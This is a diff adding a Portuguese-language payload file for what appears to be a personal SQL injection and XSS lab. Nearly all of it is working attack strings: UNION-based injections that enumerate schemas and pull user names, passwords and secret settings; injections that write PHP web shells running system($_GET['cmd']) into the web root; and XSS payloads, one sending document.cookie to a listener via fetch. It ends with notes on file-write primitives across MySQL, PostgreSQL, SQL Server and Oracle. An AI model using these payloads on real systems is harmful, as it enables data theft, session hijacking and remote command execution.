@@ -1,0 +1,92 @@
+# ============================================
+# PAYLOADS PARA SQL INJECTION - LAB DIEGO MARIN
+# ============================================
+
+# 1. UNION SELECT básico (5 colunas)
+' OR 1=1 UNION SELECT 1,2,3,4,5 #
+
+# 2. Descobrir todas as tabelas
+' OR 1=1 UNION SELECT 1,table_name,'tabela','info',5 FROM information_schema.tables WHERE table_schema=database() #
+
+# 3. Descobrir todas as colunas
+' OR 1=1 UNION SELECT 1,table_name,column_name,data_type,5 FROM information_schema.columns WHERE table_schema=database() #
+
+# 4. Informações do sistema
+' OR 1=1 UNION SELECT 1,user(),database(),version(),5 #
+
+# 5. Encontrar flag principal
+' OR 1=1 UNION SELECT 1,flag_name,flag_value,description,5 FROM flags #
+
+# 6. Encontrar configurações secretas
+' OR 1=1 UNION SELECT 1,config_key,config_value,'secret',5 FROM system_config WHERE is_secret=1 #
+
+# 7. Extrair senhas dos usuários
+' OR 1=1 UNION SELECT 1,nome,email,senha,5 FROM usuarios #
+
+# 8. Extrair dados concatenados
+' OR 1=1 UNION SELECT 1,CONCAT(nome,':',senha),email,'extraido',5 FROM usuarios #
+
+# 9. Descobrir todos os bancos
+' OR 1=1 UNION SELECT 1,schema_name,'database','info',5 FROM information_schema.schemata #
+
+# 10. Listar colunas da tabela usuarios
+' OR 1=1 UNION SELECT 1,column_name,data_type,'usuarios',5 FROM information_schema.columns WHERE table_schema=database() AND table_name='usuarios' #
+
+# 11. Criar shell web básica (método mais simples)
+' UNION SELECT '<?php system($_GET["cmd"]); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/shell.php' #
+
+# 11b. Criar shell usando método direto (sem UNION)
+' OR 1=1 INTO OUTFILE '/var/www/html/shell_direct.php' LINES TERMINATED BY '<?php system($_GET["cmd"]); ?>' #
+
+# 12. Criar shell com verificação
+' UNION SELECT '<?php if(isset($_GET["cmd"])){system($_GET["cmd"]);} ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/shell_secure.php' #
+
+# 13. Criar shell robusta
+' UNION SELECT '<?php if($_GET["cmd"]){echo "<pre>";system($_GET["cmd"]);echo "</pre>";} ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/shell_robust.php' #
+
+# 14. Criar arquivo para listar diretório
+' UNION SELECT '<?php system("ls -la"); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/list.php' #
+
+# 15. Ler flag do diretório raiz
+' UNION SELECT '<?php echo file_get_contents("/flag.txt"); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/read_root.php' #
+
+# 16. Ler flag do diretório web
+' UNION SELECT '<?php echo file_get_contents("/var/www/html/flag.txt"); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/read_web.php' #
+
+# 17. Ler flag oculta
+' UNION SELECT '<?php echo file_get_contents("/var/www/html/.hidden_flag"); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/read_hidden.php' #
+
+# 18. Ler flag do /etc
+' UNION SELECT '<?php echo file_get_contents("/etc/flag.txt"); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/read_etc.php' #
+
+# 19. Shell para explorar sistema
+' UNION SELECT '<?php system($_GET["cmd"]); ?>' FROM (SELECT 1) AS dummy INTO DUMPFILE '/var/www/html/explore.php' #
+
+# ============================================
+# PAYLOADS PARA XSS
+# ============================================
+# + = %2B
+<img src=x onerror="document.getElementById('xssOutput').textContent='COOKIE: '+document.cookie">
+<img src=x onerror="document.getElementById('xssOutput').textContent='VULNERAVEL XSS'">
+
+<img src=x onerror="setTimeout(() => window.location='http://127.0.0.1:8081/pwned.html', 5000)">
+<img src=x onerror="fetch('http://127.0.0.1:8000?cookie='+document.cookie)">
+
+# ============================================
+# GRAVAR ARQUIVOS COM SQL
+# ============================================
+
+MySQL/MariaDB
+✅ INTO OUTFILE/DUMPFILE
+
+PostgreSQL
+⚙️ COPY TO/FROM, pg_write_file()
+Precisa de privilégios elevados
+
+SQL Server
+⚙️ xp_cmdshell, BULK INSERT
+Depende de permissões e configurações
+
+Oracle
+⚙️ UTL_FILE, DBMS_LOB
+Precisa de privilégios no diretório Oracle
